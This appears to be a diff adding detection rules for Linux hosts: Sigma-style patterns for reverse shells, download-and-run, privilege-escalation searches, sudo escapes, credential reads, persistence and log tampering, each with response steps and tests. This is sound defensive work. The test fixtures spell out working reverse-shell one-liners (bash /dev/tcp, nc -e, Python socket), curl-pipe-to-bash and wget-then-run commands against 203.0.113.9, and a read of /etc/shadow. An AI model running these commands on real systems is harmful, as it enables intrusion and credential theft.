@@ -1,0 +1,519 @@
+title: Shell that is connected to the network
+id: linux-reverse-shell
+status: stable
+description: A command line that hands a shell to another machine, as the usual collections of reverse shells contain it.
+references: [https://attack.mitre.org/techniques/T1059/004/]
+tags: [attack.execution, attack.command_and_control, attack.t1059.004, attack.t1071]
+falsepositives: ['Nearly none, apart from exercises']
+level: critical
+logsource: {category: process_creation}
+detection:
+  bash:
+    CommandLine|re: '(?:ba|z|k|da)?sh\s+-i\b.*(?:/dev/(?:tcp|udp)/|[<>]&\s*\d)'
+  devtcp:
+    CommandLine|contains: ['/dev/tcp/', '/dev/udp/']
+  netcat:
+    CommandLine|re: '\b(?:nc|ncat|netcat|nc\.traditional)\b.*\s-(?:\w*e|-exec|-sh-exec|c)\s*\S*(?:sh|cmd|bash)'
+  fifo:
+    CommandLine|re: 'mkfifo\s+\S+.*\|\s*(?:nc|ncat|netcat|openssl|telnet)\b'
+  socat:
+    CommandLine|re: 'socat\b.*(?i:exec):.*(?:sh|bash).*(?i:tcp|openssl)|socat\b.*(?i:tcp|openssl).*(?i:exec):.*(?:sh|bash)'
+  scripts:
+    CommandLine|re: '(?:python[\d.]*|perl|ruby|php|lua|node)\b.*\s-(?:c|e|r)\b.*(?i:socket|fsockopen|TCPSocket|net\.connect).*(?:sh|dup2|exec|spawn|popen)'
+  condition: 1 of them
+tameng:
+  confidence: 0.95
+  entity: [host.name]
+  response:
+    - Isolate the machine and keep its memory and disks for the investigation.
+    - Find out how the command got there. The parent process and the web logs of the minutes before usually tell.
+    - Block the address in the command.
+  tests:
+    - {name: bash, fires: true, lines: ['type=EXECVE msg=audit(1764576000.123:4242): argc=3 a0="bash" a1="-c" a2=62617368202D69203E26202F6465762F7463702F3230332E302E3131332E392F3434343420303E2631']}
+    - {name: netcat from cron, fires: true, lines: ['Dec  1 08:00:00 web-1 CRON[7]: (www-data) CMD (nc -e /bin/sh 203.0.113.9 4444)']}
+    - {name: python, fires: true, events: [{event.category: process, log.category: process_creation, process.command_line: 'python3 -c import socket,subprocess,os;s=socket.socket();s.connect(("203.0.113.9",4444));os.dup2(s.fileno(),0);subprocess.call(["/bin/sh","-i"])'}]}
+    - {name: a backup, fires: false, lines: ['Dec  1 08:00:00 web-1 CRON[7]: (root) CMD (/usr/local/bin/backup.sh --target nas-1)']}
+    - {name: a port check, fires: false, lines: ['Dec  1 08:00:00 web-1 CRON[7]: (root) CMD (nc -z db-1 5432 && echo ok)']}
+---
+title: Program is downloaded and run at once
+id: linux-download-and-run
+description: A script is fetched from the network and passed to a shell without anybody looking at it.
+tags: [attack.execution, attack.command_and_control, attack.t1059.004, attack.t1105]
+falsepositives: ['The installation of software the way many projects recommend it (curl | sh)']
+level: high
+logsource: {category: process_creation}
+detection:
+  pipe:
+    CommandLine|re: '\b(?:curl|wget|fetch|lwp-download)\b[^|;&]*(?:https?://|ftp://|\d{1,3}(?:\.\d{1,3}){3})[^|;&]*\|\s*(?:sudo\s+)?(?:(?:ba|z|k|da)?sh|python[\d.]*|perl|php|ruby)\b'
+  then:
+    CommandLine|re: '\b(?:curl|wget)\b.*(?:/tmp/|/dev/shm/|/var/tmp/)\S+.*(?:;|&&)\s*(?:chmod\s+\S+\s+)?\S*(?:/tmp/|/dev/shm/|/var/tmp/|\./)'
+  substitution:
+    CommandLine|re: '(?:ba|z|k|da)?sh\s+(?:-c\s+)?["'']?(?:<\(|\$\(|`)\s*(?:curl|wget)\b'
+  condition: 1 of them
+tameng:
+  confidence: 0.75
+  entity: [host.name]
+  response: [Look at what was downloaded., 'If nobody has asked for it, isolate the machine.', Block the address that it came from.]
+  tests:
+    - {name: curl into a shell, fires: true, lines: ['Dec  1 08:00:00 web-1 CRON[7]: (www-data) CMD (curl -fsSL http://203.0.113.9/x.sh | bash)']}
+    - {name: into tmp, fires: true, lines: ['Dec  1 08:00:00 web-1 CRON[7]: (www-data) CMD (wget -q http://203.0.113.9/x -O /tmp/x; chmod +x /tmp/x; /tmp/x)']}
+    - {name: a health check, fires: false, lines: ['Dec  1 08:00:00 web-1 CRON[7]: (root) CMD (curl -fsS https://status.example.com/ping/42 > /dev/null)']}
+---
+title: Program started from a directory that everybody can write to
+id: linux-run-from-tmp
+description: A program was started from /tmp, /var/tmp or /dev/shm, where attackers put their tools because it needs no permission.
+tags: [attack.execution, attack.stealth, attack.t1059, attack.t1036.005]
+falsepositives: [Installers and compilers that unpack themselves there]
+level: medium
+logsource: {category: process_creation}
+detection:
+  selection:
+    Image|startswith: ['/tmp/', '/var/tmp/', '/dev/shm/', '/run/shm/']
+  known:
+    Image|re: '^/(?:var/)?tmp/(?:go-build|pip-|npm-|yarn|dpkg|apt-|rust|cc|tmp\.\w+/(?:install|configure))'
+  condition: selection and not known
+tameng:
+  confidence: 0.55
+  entity: [host.name, process.executable]
+  response: [Find out what the program is and who started it., 'Mount /tmp and /dev/shm with noexec, if nothing needs it.']
+  tests:
+    - {name: shm, fires: true, lines: ['type=EXECVE msg=audit(1764576000.123:4243): argc=1 a0="/dev/shm/.x"']}
+    - {name: usual place, fires: false, lines: ['type=EXECVE msg=audit(1764576000.123:4243): argc=1 a0="/usr/bin/ls"']}
+---
+title: Search for ways to become root
+id: linux-privilege-search
+description: Commands that are run after a break-in to find a way to more rights.
+tags: [attack.discovery, attack.privilege_escalation, attack.t1083, attack.t1548.001, attack.t1068]
+falsepositives: [Security scans, Administrators who check permissions]
+level: medium
+logsource: {category: process_creation}
+detection:
+  suid:
+    CommandLine|re: '\bfind\b.*-perm\s+[-/]?(?:u=s|g=s|\+?[2-7]000|[-/]?[46]000)'
+  tools:
+    CommandLine|contains: [linpeas, linenum, linux-exploit-suggester, lse.sh, pspy64, pspy32, traitor-amd64, unix-privesc-check]
+  caps:
+    CommandLine|re: '\bgetcap\s+-r\s+/'
+  sudolist:
+    CommandLine|re: '^sudo\s+-n?l\b'
+    User: [www-data, nginx, apache, http, nobody, tomcat, postgres, mysql, redis]
+  condition: 1 of them
+tameng:
+  confidence: 0.75
+  entity: [host.name]
+  response: [Find out who ran the command., 'If it was a service account, treat the service as taken over.']
+  tests:
+    - {name: suid search, fires: true, lines: ['type=EXECVE msg=audit(1764576000.123:4244): argc=6 a0="find" a1="/" a2="-perm" a3="-4000" a4="-type" a5="f"']}
+    - {name: usual find, fires: false, lines: ['type=EXECVE msg=audit(1764576000.123:4244): argc=4 a0="find" a1="/var/log" a2="-mtime" a3="+7"']}
+---
+title: Command that looks around on a machine
+id: base-discovery
+name: discovery
+description: One program that tells something about the machine, its users or its network. By itself this is everyday work.
+level: informational
+logsource: {category: process_creation}
+detection:
+  selection:
+    process.name: [whoami, id, groups, uname, hostname, hostnamectl, uptime, w, who, last, lastlog, getent, ps, pstree, lsof, ss, netstat, ip, ifconfig, arp, route, resolvectl, env, printenv, mount, lsblk, df, lscpu, lsmod, dpkg, rpm, apt-cache, systemctl, crontab, getcap, nproc, lspci, dmidecode, docker, kubectl]
+  condition: selection
+---
+title: Somebody gets to know a machine
+id: linux-discovery-burst
+description: Within a few minutes, one user started eight or more different programs that describe the machine, its users and its network. A person who administers a machine knows it. Intruders and programs that attack by themselves have to find out where they are, whatever tool they use.
+references: [https://attack.mitre.org/tactics/TA0007/]
+tags: [attack.discovery, attack.t1082, attack.t1033, attack.t1057, attack.t1049, attack.t1016]
+falsepositives: [Tools that take an inventory or configure machines, Scripts that greet at the login, The first visit of a new administrator]
+level: medium
+correlation:
+  type: value_count
+  rules: [discovery]
+  group-by: [host.name, user.name]
+  timespan: 5m
+  condition: {field: process.name, gte: 8}
+tameng:
+  confidence: 0.6
+  response: [Ask the person whether this was them., 'If it was a service account, treat the service as taken over and isolate the machine.', 'If a tool does this on purpose, write an exception for its user.']
+  tests:
+    - name: ten different ones by the account of a web server
+      fires: true
+      every: 6s
+      events:
+        - {event.category: process, log.category: process_creation, host.name: app-1, user.name: www-data, process.name: whoami, process.command_line: 'whoami'}
+        - {event.category: process, log.category: process_creation, host.name: app-1, user.name: www-data, process.name: id, process.command_line: 'id'}
+        - {event.category: process, log.category: process_creation, host.name: app-1, user.name: www-data, process.name: uname, process.command_line: 'uname -a'}
+        - {event.category: process, log.category: process_creation, host.name: app-1, user.name: www-data, process.name: ps, process.command_line: 'ps aux'}
+        - {event.category: process, log.category: process_creation, host.name: app-1, user.name: www-data, process.name: ss, process.command_line: 'ss -tlnp'}
+        - {event.category: process, log.category: process_creation, host.name: app-1, user.name: www-data, process.name: ip, process.command_line: 'ip addr'}
+        - {event.category: process, log.category: process_creation, host.name: app-1, user.name: www-data, process.name: getent, process.command_line: 'getent passwd'}
+        - {event.category: process, log.category: process_creation, host.name: app-1, user.name: www-data, process.name: mount, process.command_line: 'mount'}
+        - {event.category: process, log.category: process_creation, host.name: app-1, user.name: www-data, process.name: last, process.command_line: 'last -n 20'}
+        - {event.category: process, log.category: process_creation, host.name: app-1, user.name: www-data, process.name: hostname, process.command_line: 'hostname -f'}
+    - name: one again and again
+      fires: false
+      repeat: 40
+      every: 5s
+      events: [{event.category: process, log.category: process_creation, host.name: app-1, user.name: monitor, process.name: ps, process.command_line: 'ps aux'}]
+    - name: the same ten over a working day
+      fires: false
+      every: 40m
+      events:
+        - {event.category: process, log.category: process_creation, host.name: app-1, user.name: alice, process.name: whoami, process.command_line: 'whoami'}
+        - {event.category: process, log.category: process_creation, host.name: app-1, user.name: alice, process.name: id, process.command_line: 'id'}
+        - {event.category: process, log.category: process_creation, host.name: app-1, user.name: alice, process.name: uname, process.command_line: 'uname -a'}
+        - {event.category: process, log.category: process_creation, host.name: app-1, user.name: alice, process.name: ps, process.command_line: 'ps aux'}
+        - {event.category: process, log.category: process_creation, host.name: app-1, user.name: alice, process.name: ss, process.command_line: 'ss -tlnp'}
+        - {event.category: process, log.category: process_creation, host.name: app-1, user.name: alice, process.name: ip, process.command_line: 'ip addr'}
+        - {event.category: process, log.category: process_creation, host.name: app-1, user.name: alice, process.name: getent, process.command_line: 'getent passwd'}
+        - {event.category: process, log.category: process_creation, host.name: app-1, user.name: alice, process.name: mount, process.command_line: 'mount'}
+        - {event.category: process, log.category: process_creation, host.name: app-1, user.name: alice, process.name: last, process.command_line: 'last -n 20'}
+        - {event.category: process, log.category: process_creation, host.name: app-1, user.name: alice, process.name: hostname, process.command_line: 'hostname -f'}
+---
+title: Attack tool on a machine of your own
+id: attack-tool-started
+description: A program for scanning, guessing passwords or exploiting was started here. On a server it has no business. The list only knows common names; other rules look at what is done.
+tags: [attack.discovery, attack.credential_access, attack.t1046, attack.t1110]
+falsepositives: [The machine of a security team, An agreed penetration test]
+level: high
+logsource: {category: process_creation}
+detection:
+  tool:
+    process.command_line|re: '^(?:sudo\s+)?(?:\S*/)?(?:nmap|masscan|zmap|rustscan|naabu|nuclei|sqlmap(?:\.py)?|ghauri|ffuf|feroxbuster|gobuster|dirsearch(?:\.py)?|wfuzz|nikto(?:\.pl)?|wpscan|hydra|medusa|ncrack|patator|crackmapexec|netexec|nxc|evil-winrm|responder|chisel|ligolo-(?:ng|agent|proxy)|msfconsole|msfvenom|metasploit|kerbrute|bloodhound-python|impacket-\S+|hashcat|john)(?:\s|$)'
+  script:
+    process.command_line|re: '^\S*(?:python[0-9.]*|perl|ruby)\s+(?:-\S+\s+)*\S*(?:sqlmap|dirsearch|nikto|linkfinder|secretsdump|psexec|wmiexec|smbexec|GetUserSPNs|GetNPUsers)(?:\.py|\.pl)?(?:\s|$)'
+  condition: 1 of them
+tameng:
+  confidence: 0.7
+  entity: [host.name, user.name]
+  response: ['Find out who started it, and against what.', 'If nobody has agreed to it, isolate the machine: it is used to attack others.']
+  tests:
+    - {name: scanner, fires: true, events: [{event.category: process, log.category: process_creation, host.name: app-1, user.name: www-data, process.name: nmap, process.command_line: '/usr/bin/nmap -sV 10.0.0.0/24'}]}
+    - {name: script, fires: true, events: [{event.category: process, log.category: process_creation, host.name: app-1, user.name: www-data, process.name: python3, process.command_line: 'python3 /tmp/x/sqlmap.py -u http://10.0.0.5/?id=1 --batch'}]}
+    - {name: a file with such a name, fires: false, events: [{event.category: process, log.category: process_creation, host.name: app-1, user.name: alice, process.name: vim, process.command_line: 'vim /srv/notes/nmap results.txt'}]}
+    - {name: a user called john, fires: false, events: [{event.category: process, log.category: process_creation, host.name: app-1, user.name: root, process.name: chown, process.command_line: 'chown john /srv/shop'}]}
+---
+title: Known way from sudo to a root shell
+id: linux-sudo-shell-escape
+description: A harmless program was started with sudo in a way that opens a root shell, as GTFOBins describes it.
+references: [https://gtfobins.github.io/]
+tags: [attack.privilege_escalation, attack.t1548.003]
+falsepositives: [Nearly none]
+level: high
+logsource: {category: process_creation}
+detection:
+  parent:
+    process.parent.name: sudo
+  escape:
+    CommandLine|re: '\bfind\b.*-exec\s+/?(?:\w+/)*(?:ba|z|k|da)?sh\b|\b(?:vim?|view|ex)\b.*-c\s*[''"]?:?!|\bawk\b.*system\(|\b(?:python[\d.]*|perl|ruby|lua|node|php)\b.*(?:os\.(?:system|exec\w*|spawn\w*)|pty\.spawn|exec\s*[("'']/bin|child_process)|\btar\b.*--checkpoint-action|\benv\s+/bin/(?:ba)?sh|\b(?:less|more|man)\b.*!/bin|\bnmap\b.*--(?:interactive|script=)|\bzip\b.*-TT|\bgit\b.*core\.pager|\bsystemctl\b.*!sh|\bdocker\b.*run\b.*-v\s+/:/'
+  condition: parent and escape
+tameng:
+  confidence: 0.85
+  entity: [host.name, user.name]
+  response: [Ask the user., 'Remove the program from the sudoers file, or replace it with a narrow command.', Look at what was done as root afterwards.]
+  tests:
+    - {name: find, fires: true, lines: ['Dec  1 08:00:00 web-1 sudo:   deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/find . -exec /bin/sh ; -quit']}
+    - {name: usual, fires: false, lines: ['Dec  1 08:00:00 web-1 sudo:   deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx']}
+---
+title: Attempt to use sudo without permission
+id: base-sudo-refused
+name: sudo_refused
+level: informational
+detection:
+  selection:
+    event.action: [privileged-command, sudo-refused, privilege-escalation]
+    event.outcome: failure
+  condition: selection
+---
+title: Repeated refusals of sudo or su
+id: linux-sudo-refused
+description: An account tried several times to get root rights that it does not have.
+tags: [attack.privilege_escalation, attack.t1548.003]
+falsepositives: [Somebody who mistypes the password]
+level: medium
+correlation:
+  type: event_count
+  rules: sudo_refused
+  group-by: [host.name, user.name]
+  timespan: 10m
+  condition: {gte: 3}
+tameng:
+  confidence: 0.7
+  response: [Ask the user., 'If the account belongs to a service, treat the service as taken over.']
+  tests:
+    - name: three times
+      fires: true
+      repeat: 3
+      every: 20s
+      lines: ['Dec  1 08:00:00 web-1 sudo:  www-data : user NOT in sudoers ; TTY=unknown ; PWD=/var/www ; USER=root ; COMMAND=/bin/bash {n}']
+    - name: once
+      fires: false
+      lines: ['Dec  1 08:00:00 web-1 sudo:  alice : 3 incorrect password attempts ; TTY=pts/0 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/apt update']
+---
+title: Service account uses sudo
+id: linux-service-account-sudo
+description: The account of a web server or database started something as root. These accounts should never need that.
+tags: [attack.privilege_escalation, attack.t1548.003]
+falsepositives: [Applications that restart a service this way on purpose]
+level: high
+detection:
+  selection:
+    event.action: privileged-command
+    user.name: [www-data, nginx, apache, http, nobody, tomcat, postgres, mysql, redis, mongodb, node]
+  condition: selection
+tameng:
+  confidence: 0.7
+  entity: [host.name, user.name]
+  response: [Check whether the application really does that., 'If not, treat the service as taken over and isolate the machine.']
+  tests:
+    - {name: web server, fires: true, lines: ['Dec  1 08:00:00 web-1 sudo: www-data : TTY=unknown ; PWD=/var/www ; USER=root ; COMMAND=/bin/bash']}
+    - {name: administrator, fires: false, lines: ['Dec  1 08:00:00 web-1 sudo: alice : TTY=pts/0 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/apt update']}
+---
+title: Shell started by a web server or database
+id: linux-service-spawns-shell
+description: A web server, application server or database started a shell. That is what a web shell or an injected command looks like from the inside.
+tags: [attack.execution, attack.persistence, attack.t1059.004, attack.t1505.003]
+falsepositives: [Applications that call other programs through a shell]
+level: high
+logsource: {category: process_creation}
+detection:
+  parent:
+    process.parent.name: [nginx, httpd, apache2, lighttpd, caddy, tomcat, java, postgres, mysqld, mariadbd, redis-server, mongod, gunicorn, uwsgi]
+  php: # php-fpm, php-fpm8.4, php84-fpm, php-cgi, php-cgi8.3
+    process.parent.name|re: '^php[0-9.]*-(?:fpm|cgi)[0-9.]*$'
+  shell:
+    process.name: [sh, bash, dash, zsh, ksh, ash]
+  busybox: # one program for everything, for example in Alpine
+    process.name: busybox
+    process.command_line|re: '^(?:\S*/)?(?:busybox\s+)?(?:\S*/)?(?:sh|ash)(?:\s|$)'
+  condition: (parent or php) and (shell or busybox)
+tameng:
+  confidence: 0.6
+  entity: [host.name, process.parent.name]
+  response: [Look at the command line and at the web requests of the same second., 'If the application does this on purpose, write an exception for exactly this command.', 'Otherwise isolate the machine.']
+  tests:
+    - {name: php, fires: true, events: [{event.category: process, log.category: process_creation, process.parent.name: php-fpm, process.name: sh, process.command_line: 'sh -c id'}]}
+    - {name: a new version of php, fires: true, events: [{event.category: process, log.category: process_creation, process.parent.name: php-fpm8.5, process.name: dash, process.command_line: 'sh -c id'}]}
+    - {name: php in Alpine, fires: true, events: [{event.category: process, log.category: process_creation, process.parent.name: php-fpm84, process.name: busybox, process.command_line: 'sh -c id'}]}
+    - {name: php and another program of busybox, fires: false, events: [{event.category: process, log.category: process_creation, process.parent.name: php-fpm84, process.name: busybox, process.command_line: '/bin/gzip -c dump.sql'}]}
+    - {name: systemd, fires: false, events: [{event.category: process, log.category: process_creation, process.parent.name: systemd, process.name: sh, process.command_line: 'sh -c /etc/rc.local'}]}
+---
+title: Reading of password hashes and keys
+id: linux-credential-files
+description: A command line that opens the files with password hashes, private keys or cloud credentials.
+tags: [attack.credential_access, attack.t1003.008, attack.t1552.001, attack.t1552.004]
+falsepositives: [Backups, Configuration management]
+level: high
+logsource: {category: process_creation}
+detection:
+  files:
+    CommandLine|re: '\b(?:cat|less|more|head|tail|cp|scp|rsync|tar|base64|xxd|strings|grep|vim?|nano|curl|dd|unshadow)\b.*(?:/etc/(?:shadow|gshadow|sudoers)\b|/\.ssh/id_\w+(?:\s|$)|/\.aws/credentials|/\.kube/config|/\.docker/config\.json|/proc/\d+/environ|/run/secrets/|/var/run/secrets/kubernetes)'
+  tools:
+    CommandLine|contains: [mimipenguin, lazagne, unshadow, swap_digger]
+  condition: 1 of them
+tameng:
+  confidence: 0.65
+  entity: [host.name, user.name]
+  response: [Find out who read the file and why., 'If it was not on purpose, change all passwords and keys that were in it.']
+  tests:
+    - {name: shadow, fires: true, lines: ['Dec  1 08:00:00 web-1 sudo: deploy : TTY=pts/0 ; PWD=/tmp ; USER=root ; COMMAND=/usr/bin/cat /etc/shadow']}
+    - {name: a usual file, fires: false, lines: ['Dec  1 08:00:00 web-1 sudo: deploy : TTY=pts/0 ; PWD=/tmp ; USER=root ; COMMAND=/usr/bin/cat /etc/hosts']}
+---
+title: New user
+id: linux-user-created
+description: A user was created on a machine.
+tags: [attack.persistence, attack.t1136.001]
+falsepositives: [Administration, Installation of software]
+level: low
+detection:
+  selection:
+    event.action: [user-created, user-enabled]
+  condition: selection
+tameng:
+  confidence: 0.5
+  entity: [host.name, user.target.name]
+  response: [Ask who created the user and why.]
+  tests:
+    - {name: useradd, fires: true, lines: ['Dec  1 08:00:00 web-1 useradd[7]: new user: name=support, UID=1005, GID=1005, home=/home/support, shell=/bin/bash, from=/dev/pts/0']}
+    - {name: deleted, fires: false, lines: ["Dec  1 08:00:00 web-1 userdel[7]: delete user 'support'"]}
+---
+title: Second user with the rights of root
+id: linux-uid-zero
+description: A user with the number 0 was created. It has all rights of root under another name.
+tags: [attack.persistence, attack.privilege_escalation, attack.t1136.001, attack.t1078.003]
+falsepositives: [Nearly none]
+level: critical
+detection:
+  selection:
+    event.action: user-created
+    user.id: '0'
+  condition: selection
+tameng:
+  confidence: 0.95
+  entity: [host.name, user.target.name]
+  response: [Isolate the machine., Remove the user., 'Find out who did it, because that person was root already.']
+  tests:
+    - {name: uid 0, fires: true, lines: ['Dec  1 08:00:00 web-1 useradd[7]: new user: name=toor, UID=0, GID=0, home=/root, shell=/bin/bash, from=none']}
+    - {name: usual, fires: false, lines: ['Dec  1 08:00:00 web-1 useradd[7]: new user: name=support, UID=1005, GID=1005, home=/home/support, shell=/bin/bash, from=none']}
+---
+title: Member added to a group with full rights
+id: privileged-group-member
+description: Somebody was added to a group whose members can become administrators.
+tags: [attack.persistence, attack.privilege_escalation, attack.t1098.007]
+falsepositives: [Administration]
+level: medium
+detection:
+  selection:
+    event.action: group-member-added
+    group.name: [sudo, wheel, admin, root, docker, lxd, disk, shadow, Administrators, Domain Admins, Enterprise Admins, Schema Admins, Backup Operators, Account Operators, Remote Desktop Users]
+  condition: selection
+tameng:
+  confidence: 0.6
+  entity: [host.name, group.name]
+  response: [Ask who approved it., 'If nobody did, remove the member and look at what the account has done.']
+  tests:
+    - {name: sudo, fires: true, lines: ["Dec  1 08:00:00 web-1 usermod[7]: add 'support' to group 'sudo'"]}
+    - {name: harmless group, fires: false, lines: ["Dec  1 08:00:00 web-1 usermod[7]: add 'support' to group 'video'"]}
+---
+title: Key or start file that opens a way back in
+id: linux-persistence-file
+description: A file was changed that is run or trusted at every start or login.
+tags: [attack.stealth, attack.persistence, attack.t1098.004, attack.t1053.003, attack.t1543.002, attack.t1546.004, attack.t1574.006]
+falsepositives: [Administration, Updates, Configuration management]
+level: medium
+detection:
+  selection:
+    event.category: file
+    event.action: [created, changed]
+  place:
+    file.path|re: '(?:/\.ssh/authorized_keys2?$|^/etc/(?:cron|ld\.so\.preload|rc\.local|profile\.d/|sudoers|pam\.d/|systemd/system/)|^/var/spool/cron/|/\.(?:bashrc|bash_profile|profile|zshrc)$|^/etc/(?:passwd|shadow|group|ssh/sshd_config)$)'
+  condition: selection and place
+tameng:
+  confidence: 0.45
+  entity: [host.name, file.path]
+  response: [Compare the file with the version before., 'If nobody has changed it on purpose, treat the machine as taken over.']
+  tests:
+    - {name: key, fires: true, events: [{event.category: file, event.action: changed, host.name: web-1, file.path: /root/.ssh/authorized_keys}]}
+    - {name: web page, fires: false, events: [{event.category: file, event.action: changed, host.name: web-1, file.path: /var/www/index.html}]}
+---
+title: Library that is loaded into every program
+id: linux-ld-preload
+description: '/etc/ld.so.preload was created or changed. Rootkits use it to hide in every program.'
+tags: [attack.execution, attack.stealth, attack.t1574.006, attack.t1014]
+falsepositives: [A few monitoring products]
+level: high
+detection:
+  file:
+    event.category: file
+    file.path: /etc/ld.so.preload
+    event.action: [created, changed]
+  command:
+    process.command_line|re: '(?:>|tee|cp|mv|vim?|nano)\s*\S*\s*/etc/ld\.so\.preload'
+  condition: 1 of them
+tameng:
+  confidence: 0.85
+  entity: [host.name]
+  response: [Isolate the machine., 'Investigate it from outside, because programs on it may lie.']
+  tests:
+    - {name: created, fires: true, events: [{event.category: file, event.action: created, host.name: web-1, file.path: /etc/ld.so.preload}]}
+    - {name: cache, fires: false, events: [{event.category: file, event.action: changed, host.name: web-1, file.path: /etc/ld.so.cache}]}
+---
+title: Script in a directory of a web server
+id: linux-webshell-file
+description: A script file appeared in a directory for uploads, or anywhere below a web root while nobody was deploying.
+tags: [attack.persistence, attack.t1505.003]
+falsepositives: [Deployment of a new version]
+level: medium
+detection:
+  selection:
+    event.category: file
+    event.action: created
+  script:
+    file.path|re: '(?i)^/(?:var/www|srv|usr/share/nginx|opt|home/[^/]+/public_html)/.*\.(?:php\d?|phtml|phar|jsp|jspx|asp|aspx|cgi)$'
+  condition: selection and script
+tameng:
+  confidence: 0.5
+  entity: [host.name, file.path]
+  response: [Look at the content of the file., 'If it is not part of the application, keep a copy and remove it.', Find the request that has written it.]
+  tests:
+    - {name: php in uploads, fires: true, events: [{event.category: file, event.action: created, host.name: web-1, file.path: /var/www/shop/uploads/a.php}]}
+    - {name: picture, fires: false, events: [{event.category: file, event.action: created, host.name: web-1, file.path: /var/www/shop/uploads/a.jpg}]}
+---
+title: Unknown kernel module
+id: linux-kernel-module
+description: The kernel loaded a module that does not belong to the distribution.
+tags: [attack.persistence, attack.privilege_escalation, attack.t1547.006]
+falsepositives: ['Drivers for graphics cards, file systems and virtual machines']
+level: medium
+detection:
+  selection:
+    event.action: kernel-module-loaded
+  known:
+    driver.name: [nvidia, nvidia_drm, nvidia_uvm, vboxdrv, vboxnetflt, vmmon, vmnet, zfs, spl, wl, falco, wireguard]
+  condition: selection and not known
+tameng:
+  confidence: 0.55
+  entity: [host.name, driver.name]
+  response: [Find out where the module comes from., 'Require signed modules (module.sig_enforce=1).']
+  tests:
+    - {name: rootkit, fires: true, lines: ['Dec  1 08:00:00 web-1 kernel: [  123.456789] diamorphine: loading out-of-tree module taints kernel.']}
+    - {name: graphics card, fires: false, lines: ['Dec  1 08:00:00 web-1 kernel: [  123.456789] nvidia: loading out-of-tree module taints kernel.']}
+---
+title: Logs were stopped or removed
+id: linux-logs-tampered
+description: Logging was stopped, or log files and the history of commands were deleted.
+tags: [attack.stealth, attack.defense_impairment, attack.t1685.006, attack.t1070.003, attack.t1685]
+falsepositives: [A restart of the machine or an update of the logging service]
+level: medium
+detection:
+  stopped:
+    event.action: [audit-changed]
+    auditd.type: DAEMON_END
+  command:
+    process.command_line|re: '\brm\b.*\s/var/log/(?:auth|secure|syslog|messages|audit|wtmp|btmp|lastlog|nginx|apache2|httpd)|\bhistory\s+-c\b|\bunset\s+HISTFILE\b|HISTFILE=/dev/null|HISTSIZE=0|(?:>|\btruncate\b.*)\s*/var/log/(?:auth|secure|syslog|messages|wtmp|btmp|lastlog)|\bsystemctl\s+(?:stop|disable|mask)\s+(?:rsyslog|auditd|syslog|falco|wazuh-agent|crowdsec|tameng)|\bservice\s+(?:rsyslog|auditd)\s+stop|\bauditctl\s+-e\s*0|\bshred\b.*/var/log/'
+  condition: 1 of them
+tameng:
+  confidence: 0.75
+  entity: [host.name]
+  response: [Rely on the copies in Tameng from now on., Find out who did it and what happened in the hour before.]
+  tests:
+    - {name: removed, fires: true, lines: ['Dec  1 08:00:00 web-1 sudo: deploy : TTY=pts/0 ; PWD=/tmp ; USER=root ; COMMAND=/usr/bin/rm -f /var/log/auth.log']}
+    - {name: rotation, fires: false, lines: ['Dec  1 08:00:00 web-1 CRON[7]: (root) CMD (/usr/sbin/logrotate /etc/logrotate.conf)']}
+---
+title: Crypto miner
+id: crypto-miner
+description: The command line or the network connection of a program that mines cryptocurrency.
+tags: [attack.impact, attack.t1496.001]
+falsepositives: [Somebody who does it on purpose]
+level: high
+detection:
+  command:
+    process.command_line|re: '(?i)\b(?:xmrig|xmr-stak|minerd|cpuminer|ccminer|kinsing|kdevtmpfsi|nbminer|t-rex)\b|stratum\+(?:tcp|ssl|tls)://|--donate-level|--coin[= ](?:monero|xmr)'
+  dns:
+    dns.question.name|re: '(?i)(?:^|\.)(?:minexmr\.com|supportxmr\.com|nanopool\.org|moneroocean\.stream|2miners\.com|hashvault\.pro|unmineable\.com|c3pool\.(?:com|org))$'
+  condition: 1 of them
+tameng:
+  confidence: 0.9
+  entity: [host.name]
+  response: [Stop the process and find out how it is started again., 'Find the way in, because the miner is only the visible part.']
+  tests:
+    - {name: xmrig, fires: true, lines: ['Dec  1 08:00:00 web-1 CRON[7]: (www-data) CMD (/tmp/xmrig -o stratum+tcp://pool.example.com:3333 -u x)']}
+    - {name: usual, fires: false, lines: ['Dec  1 08:00:00 web-1 CRON[7]: (root) CMD (/usr/bin/php /srv/shop/cron.php)']}
+---
+title: Network card listens to all traffic
+id: linux-promiscuous
+description: An interface was switched to promiscuous mode, as it is needed to record the traffic of others.
+tags: [attack.credential_access, attack.discovery, attack.t1040]
+falsepositives: [Network analysis, Bridges for virtual machines and containers]
+level: low
+detection:
+  selection:
+    event.action: promiscuous-mode
+  bridge:
+    device.name|re: '^(?:veth|br-|docker|cali|flannel|cni|virbr|tap|vnet)'
+  condition: selection and not bridge
+tameng:
+  confidence: 0.4
+  entity: [host.name, device.name]
+  response: [Find the program that records the traffic.]
+  tests:
+    - {name: eth0, fires: true, lines: ['Dec  1 08:00:00 web-1 kernel: [  123.456789] device eth0 entered promiscuous mode']}
+    - {name: container, fires: false, lines: ['Dec  1 08:00:00 web-1 kernel: [  123.456789] device veth12ab entered promiscuous mode']}
